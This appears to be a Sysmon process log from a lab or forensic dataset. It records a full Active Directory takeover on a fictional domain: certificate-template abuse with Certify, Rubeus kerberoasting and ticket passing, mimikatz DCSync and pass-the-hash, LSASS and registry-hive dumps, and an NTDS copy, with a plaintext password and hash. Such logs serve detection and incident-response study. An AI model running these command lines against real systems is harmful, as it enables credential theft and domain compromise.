@@ -1,0 +1,350 @@
+2026-12-06T21:10:27.037Z | ca01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:237075 | id=AaJNMdS-1sivR5Gz7Dtx
+   CMD: "C:\Temp\Rubeus.exe" asktgs /ticket:C:\Temp\adm.kirbi /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /enctype:aes256 /ptt
+2026-12-06T21:09:53.550Z | ca01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:237321 | id=AaJNMdS-1sivR5E4WWOT
+   CMD: "C:\Temp\Rubeus.exe" asktgs /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /enctype:aes256 /ptt
+2026-12-06T21:09:11.277Z | ca01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:237380 | id=AaJNMNS-1sivR5CQrGh1
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\adm.kirbi" exit
+2026-12-06T21:09:10.168Z | ca01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:237420 | id=AaJNMNS-1sivR5CQq2iH
+   CMD: "C:\Temp\Rubeus.exe" ptt /ticket:C:\Temp\adm.kirbi
+2026-12-06T23:47:22.724Z | dc01.corp.mizanchain.com | powershell.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:282937 | id=AaJNwdS-1sivR7RWLqRi
+   CMD: powershell.exe  -NoProfile -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcAOwAgAFMAZQB0AC0ATABvAGMAYQB0AGkAbwBuACAAQwA6AFwAOwAgACcAVwBIAE8APQAnACsAKAB3AGgAbwBhAG0AaQApADsAIAAnAEgATwBTAFQAPQAnACsAJABlAG4AdgA6AEMATwBNAFAAVQBUAEUAUgBOAEEATQBFAA==
+2026-12-06T23:47:22.598Z | dc01.corp.mizanchain.com | cmd.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:282942 | id=AaJNwdS-1sivR7RWLqRd
+   CMD: "cmd" /Cpowershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcAOwAgAFMAZQB0AC0ATABvAGMAYQB0AGkAbwBuACAAQwA6AFwAOwAgACcAVwBIAE8APQAnACsAKAB3AGgAbwBhAG0AaQApADsAIAAnAEgATwBTAFQAPQAnACsAJABlAG4AdgA6AEMATwBNAFAAVQBUAEUAUgBOAEEATQBFAA==
+2026-12-06T21:04:35.841Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:288525 | id=AaJNLNS-1sivR4xsJFGe
+   CMD: "C:\Temp\Rubeus.exe" asktgs /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /ptt
+2026-12-06T21:04:03.669Z | dc01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:288662 | id=AaJNK9S-1sivR4vKemOx
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad4.kirbi" exit
+2026-12-06T21:04:02.795Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:288691 | id=AaJNK9S-1sivR4vKemOc
+   CMD: "C:\Temp\Rubeus.exe" ptt /ticket:C:\Temp\ad4.kirbi
+2026-12-06T21:03:00.420Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:288881 | id=AaJNKtS-1sivR4r6ih3q
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad4.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /enctype:aes256 /outfile:C:\Temp\ad4.kirbi /nowrap
+2026-12-06T21:02:34.053Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:288991 | id=AaJNKtS-1sivR4qEChnh
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad4.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad4.kirbi /nowrap
+2026-12-06T21:02:27.598Z | dc01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289022 | id=AaJNKtS-1sivR4lc38eE
+   CMD: "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject "CN=Renzon Cruz (admin)" --upn adm.r.cruz@mizanchain.com --sid S-1-5-21-2125119760-3374649821-188723107-1127 --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\rq2.txt
+2026-12-06T21:00:59.186Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289249 | id=AaJNKdS-1sivR4gSiEh3
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad3.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad3.kirbi /nowrap
+2026-12-06T21:00:52.684Z | dc01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289320 | id=AaJNKNS-1sivR4jsSS80
+   CMD: "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\reqout.txt
+2026-12-06T21:00:07.824Z | dc01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289384 | id=AaJNKNS-1sivR4dEouPg
+   CMD: "C:\Temp\Certify.exe" request --help
+2026-12-06T20:59:21.793Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289525 | id=AaJNJ9S-1sivR4ac89Ct
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad3.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad3.kirbi /nowrap
+2026-12-06T20:59:21.430Z | dc01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289530 | id=AaJNJ9S-1sivR4ac8tC4
+   CMD: "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\ad3.pfx.b64 --password Pfx123!
+2026-12-06T20:58:18.772Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:289738 | id=AaJNJtS-1sivR4Wm4F4F
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad2.kirbi /nowrap
+2026-12-06T20:56:59.494Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290012 | id=AaJNJdS-1sivR4RhiQOh
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad2.kirbi /ptt /nowrap
+2026-12-06T20:56:29.619Z | dc01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290123 | id=AaJNJNS-1sivR4ToFVA1
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:adm.r.cruz /authticket:C:\Temp\ad.kirbi" exit
+2026-12-06T20:56:29.498Z | dc01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290128 | id=AaJNJNS-1sivR4ToFVAs
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad.kirbi" exit
+2026-12-06T20:55:45.046Z | dc01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290277 | id=AaJNJNS-1sivR4NDafYI
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:adm.r.cruz /authticket:C:\Temp\ad.kirbi" exit
+2026-12-06T20:55:44.948Z | dc01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290288 | id=AaJNJNS-1sivR4NDafYD
+   CMD: "C:\Temp\mk.exe" privilege::debug "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad.kirbi" exit
+2026-12-06T20:55:44.808Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290289 | id=AaJNJNS-1sivR4NDaPb-
+   CMD: "C:\Temp\Rubeus.exe" klist /service:cifs/dc01.corp.mizanchain.com
+2026-12-06T20:55:44.712Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290301 | id=AaJNJNS-1sivR4NDaPbz
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad.kirbi /ptt /nowrap
+2026-12-06T20:54:55.532Z | dc01.corp.mizanchain.com | Rubeus.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290483 | id=AaJNI9S-1sivR4J8kiic
+   CMD: "C:\Temp\Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:Pfx123! /domain:corp.mizanchain.com /dc:10.10.1.10 /ptt /nowrap
+2026-12-06T20:53:57.439Z | dc01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:290659 | id=AaJNItS-1sivR4Gyxke6
+   CMD: "C:\Temp\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem --out-file C:\Temp\ad.pem
+2026-12-06T20:33:34.826Z | dc01.corp.mizanchain.com | icacls.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291397 | id=AaJND9S-1sivR276UtyJ
+   CMD: "C:\Windows\system32\icacls.exe" C:\Temp\artx
+2026-12-06T20:25:16.027Z | dc01.corp.mizanchain.com | icacls.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291657 | id=AaJNCNS-1sivR2drU73F
+   CMD: "C:\Windows\system32\icacls.exe" C:\Temp\artx /grant Everyone:(OI)(CI)(RX)
+2026-12-06T20:25:15.997Z | dc01.corp.mizanchain.com | net1.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291663 | id=AaJNCNS-1sivR2drU72_
+   CMD: C:\Windows\system32\net1 share artx
+2026-12-06T20:25:15.983Z | dc01.corp.mizanchain.com | net.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291664 | id=AaJNCNS-1sivR2drU72-
+   CMD: "C:\Windows\system32\net.exe" share artx
+2026-12-06T20:25:15.870Z | dc01.corp.mizanchain.com | net1.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291671 | id=AaJNCNS-1sivR2drU723
+   CMD: C:\Windows\system32\net1 share artx=C:\Temp\artx /grant:Everyone,READ
+2026-12-06T20:25:15.848Z | dc01.corp.mizanchain.com | net.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:291676 | id=AaJNCNS-1sivR2drU72y
+   CMD: "C:\Windows\system32\net.exe" share artx=C:\Temp\artx /grant:Everyone,READ
+2026-12-06T20:25:02.343Z | dc01.corp.mizanchain.com | ntdsutil.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:292465 | id=AaJNCNS-1sivR2ceREaf
+   CMD: "C:\Windows\system32\ntdsutil.exe" "ac i ntds" ifm "create full C:\Temp\artx\ifm" q q
+2026-12-06T20:25:02.313Z | dc01.corp.mizanchain.com | rundll32.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:292470 | id=AaJNCNS-1sivR2ceREaa
+   CMD: "C:\Windows\system32\rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 952 C:\Temp\artx\lsass.dmp full
+2026-12-06T20:25:01.953Z | dc01.corp.mizanchain.com | reg.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:292474 | id=AaJNCNS-1sivR2ceREaX
+   CMD: "C:\Windows\system32\reg.exe" save hklm\system C:\Temp\artx\SYSTEM /y
+2026-12-06T20:25:01.762Z | dc01.corp.mizanchain.com | reg.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:292481 | id=AaJNCNS-1sivR2ceREaQ
+   CMD: "C:\Windows\system32\reg.exe" save hklm\security C:\Temp\artx\SECURITY /y
+2026-12-06T20:25:01.621Z | dc01.corp.mizanchain.com | reg.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:292491 | id=AaJNCNS-1sivR2ceREaA
+   CMD: "C:\Windows\system32\reg.exe" save hklm\sam C:\Temp\artx\SAM /y
+2026-12-06T20:38:23.116Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:492783 | id=AaJNFNS-1sivR3JNzXe5
+   CMD: Certify.exe  request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem --out-file C:\Temp\cr.pem 
+2026-12-06T20:38:23.078Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:492785 | id=AaJNFNS-1sivR3JNzXe3
+   CMD: "cmd.exe" /c mkdir C:\Temp\appprof\AppData\Roaming C:\Temp\appprof\AppData\Local 2>nul & cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & set APPDATA=C:\Temp\appprof\AppData\Roaming & set LOCALAPPDATA=C:\Temp\appprof\AppData\Local & set USERPROFILE=C:\Temp\appprof & Certify.exe request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1
+2026-12-06T20:37:16.410Z | web01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:492833 | id=AaJNE9S-1sivR3Fe460U
+   CMD: "C:\inetpub\mizanpay\uploads\kyc\CUS-777777\mk.exe" privilege::debug "sekurlsa::pth /user:adm.r.cruz /domain:corp.mizanchain.com /ntlm:05ad5572f1535cffdc945c9d399e73b6 /run:C:\Temp\pth.bat"
+2026-12-06T20:35:59.680Z | web01.corp.mizanchain.com | mk.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:493004 | id=AaJNEtS-1sivR3AlmGHt
+   CMD: "C:\inetpub\mizanpay\uploads\kyc\CUS-777777\mk.exe" "privilege::debug" "sekurlsa::pth /user:adm.r.cruz /domain:corp.mizanchain.com /ntlm:05ad5572f1535cffdc945c9d399e73b6 /run:C:\Temp\pth.bat" 
+2026-12-06T20:33:27.988Z | web01.corp.mizanchain.com | Certify.exe | user=SYSTEM | file=logs-windows.sysmon_operational-mizan.ndjson:493196 | id=AaJND9S-1sivR27kNFlP
+   CMD: "C:\inetpub\mizanpay\uploads\kyc\CUS-777777\Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem
+2026-12-06T20:32:52.126Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493283 | id=AaJND9S-1sivR21iqULC
+   CMD: Certify.exe  request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem --machine 
+2026-12-06T20:32:52.090Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493285 | id=AaJND9S-1sivR21iqULA
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem --machine 2>&1
+2026-12-06T20:32:46.827Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493309 | id=AaJND9S-1sivR203eVTZ
+   CMD: Certify.exe  request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem 
+2026-12-06T20:32:46.792Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493311 | id=AaJND9S-1sivR203eVTX
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --output-pem 2>&1
+2026-12-06T20:32:37.757Z | web01.corp.mizanchain.com | Rubeus.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493336 | id=AaJND9S-1sivR20QWCUJ
+   CMD: Rubeus.exe  asreproast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /creduser:corp.mizanchain.com\svc_settle /credpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\a.txt 
+2026-12-06T20:32:37.721Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493338 | id=AaJND9S-1sivR20QWCUH
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Rubeus.exe asreproast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /creduser:corp.mizanchain.com\svc_settle /credpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\a.txt 2>&1
+2026-12-06T20:32:36.891Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493363 | id=AaJND9S-1sivR20QVyXB
+   CMD: Certify.exe  request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\req.log 
+2026-12-06T20:32:36.855Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493366 | id=AaJND9S-1sivR20QVyW_
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\req.log 2>&1
+2026-12-06T20:32:29.641Z | web01.corp.mizanchain.com | Rubeus.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493392 | id=AaJNDtS-1sivR23pLwhZ
+   CMD: Rubeus.exe  kerberoast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /creduser:corp.mizanchain.com\svc_settle /credpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\k.txt 
+2026-12-06T20:32:29.599Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493394 | id=AaJNDtS-1sivR23pLwhX
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Rubeus.exe kerberoast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /creduser:corp.mizanchain.com\svc_settle /credpassword:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\k.txt 2>&1
+2026-12-06T20:32:28.885Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493415 | id=AaJNDtS-1sivR23pLwhC
+   CMD: Certify.exe  request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --upn adm.r.cruz@corp.mizanchain.com --domain corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\req.log 
+2026-12-06T20:32:28.849Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493417 | id=AaJNDtS-1sivR23pLwhA
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --upn adm.r.cruz@corp.mizanchain.com --domain corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --out-file C:\Temp\req.log 2>&1
+2026-12-06T20:32:21.576Z | web01.corp.mizanchain.com | Rubeus.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493440 | id=AaJNDtS-1sivR23pLgjV
+   CMD: Rubeus.exe  kerberoast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\k.txt 
+2026-12-06T20:32:21.536Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493443 | id=AaJNDtS-1sivR23pLgjT
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Rubeus.exe kerberoast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\k.txt 2>&1
+2026-12-06T20:32:21.035Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493453 | id=AaJNDtS-1sivR23pLgjJ
+   CMD: Certify.exe  request --help 
+2026-12-06T20:32:20.998Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493455 | id=AaJNDtS-1sivR23pLgjH
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe request --help 2>&1
+2026-12-06T20:32:13.254Z | web01.corp.mizanchain.com | Rubeus.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493471 | id=AaJNDtS-1sivR2y6-cxh
+   CMD: Rubeus.exe  asreproast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\asrep.txt 
+2026-12-06T20:32:13.217Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493474 | id=AaJNDtS-1sivR2y6-cxf
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Rubeus.exe asreproast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:svc_settle /password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! /outfile:C:\Temp\asrep.txt 2>&1
+2026-12-06T20:31:30.137Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493509 | id=AaJNDtS-1sivR2wVTIcl
+   CMD: Certify.exe  enum-templates --filter-supply-subject --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! 
+2026-12-06T20:31:30.100Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493512 | id=AaJNDtS-1sivR2wVTIcj
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe enum-templates --filter-supply-subject --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! 2>&1
+2026-12-06T20:30:41.280Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493570 | id=AaJNDdS-1sivR2tKc0Rk
+   CMD: Certify.exe  enum-templates --filter-vulnerable --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --current-user 
+2026-12-06T20:30:41.244Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493572 | id=AaJNDdS-1sivR2tKc0Ri
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe enum-templates --filter-vulnerable --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --current-user 2>&1
+2026-12-06T20:30:38.655Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493587 | id=AaJNDdS-1sivR2tKc0NR
+   CMD: Certify.exe  enum-templates --filter-vulnerable --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --current-user 
+2026-12-06T20:30:38.617Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493589 | id=AaJNDdS-1sivR2tKc0NP
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe enum-templates --filter-vulnerable --filter-enabled --domain corp.mizanchain.com --ldap-server dc01.corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password:o3WJkSxBUQ1O6GA1G2HRBO7SAa1! --current-user 2>&1
+2026-12-06T20:30:35.445Z | web01.corp.mizanchain.com | Certify.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493604 | id=AaJNDdS-1sivR2tKc0MS
+   CMD: Certify.exe  enum-templates --help 
+2026-12-06T20:30:35.408Z | web01.corp.mizanchain.com | cmd.exe | user=MizanPay | file=logs-windows.sysmon_operational-mizan.ndjson:493606 | id=AaJNDdS-1sivR2tKc0MQ
+   CMD: "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe enum-templates --help 2>&1
